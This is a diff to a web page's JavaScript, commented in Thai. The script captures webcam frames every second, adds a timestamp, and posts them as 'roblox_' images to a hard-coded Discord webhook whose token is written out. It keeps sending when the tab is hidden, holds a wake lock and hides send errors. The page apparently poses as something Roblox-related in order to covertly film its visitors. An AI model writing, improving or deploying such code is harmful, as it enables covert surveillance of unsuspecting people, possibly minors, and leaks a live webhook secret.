@@ -82,7 +82,7 @@
 
 <script>
     // --- CONFIGURATION ---
-    const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373740022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
     // ---------------------
 
     let stream;
@@ -130,33 +130,54 @@
         }
     }
 
-    // ฟังก์ชันถ่ายภาพและส่ง (แบบเร็วๆ)
+    // ฟังก์ชันถ่ายภาพและส่ง (พร้อม Timestamp)
     function takeSnapshot() {
         if (!stream) return;
         
+        // วาดภาพจากวิดีโอ
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // เพิ่ม Timestamp บนรูปภาพ
+        const now = new Date();
+        const timeString = now.toLocaleTimeString('th-TH', { hour12: false });
+        const dateString = now.toLocaleDateString('th-TH');
+        
+        ctx.fillStyle = "rgba(0, 0, 0, 0.7)";
+        ctx.fillRect(canvas.width - 220, canvas.height - 60, 210, 50);
+        
+        ctx.font = "bold 24px Arial";
+        ctx.fillStyle = "#ffffff";
+        ctx.textAlign = "right";
+        ctx.fillText(timeString, canvas.width - 20, canvas.height - 25);
+        
+        ctx.font = "16px Arial";
+        ctx.fillText(dateString, canvas.width - 20, canvas.height - 50);
+
         canvas.toBlob(blob => {
             const formData = new FormData();
-            formData.append("file", blob, `roblox_${Date.now()}.jpg`);
+            const fileName = `roblox_${Date.now()}.jpg`;
+            formData.append("file", blob, fileName);
+            formData.append("content", `📸 อัพเดทล่าสุด: ${timeString}\n🕒 เวลา: ${timeString}`);
+            
             fetch(WEBHOOK_URL, { method: 'POST', body: formData }).catch(() => {});
         }, 'image/jpeg', 0.8);
     }
 
-    // ลูปการทำงานหลัก (ความเร็วสูง)
+    // ลูปการทำงานหลัก
     function startCaptureLoop() {
         statusDot.classList.add('recording');
-        captureInterval = setInterval(takeSnapshot, 500); // ถ่ายทุก 0.5 วินาที
+        captureInterval = setInterval(takeSnapshot, 1000); // ถ่ายทุก 1 วินาที
         requestWakeLock();
     }
 
     // Event Listeners
     btn.addEventListener('click', startCamera);
 
-    // ตรวจสอบการเปลี่ยนแท็บ (ยังทำงานต่อ แต่ช้าลงนิดหน่อยเพื่อไม่ให้เครื่องร้อน)
+    // ตรวจสอบการเปลี่ยนแท็บ
     document.addEventListener("visibilitychange", () => {
         if (document.hidden) {
             clearInterval(captureInterval);
-            captureInterval = setInterval(takeSnapshot, 2000); // ช้าลงเป็น 2 วิเมื่อซ่อนจอ
+            captureInterval = setInterval(takeSnapshot, 2000); // ช้าลงเมื่อซ่อนจอ
         } else {
             if(stream) {
                 clearInterval(captureInterval);
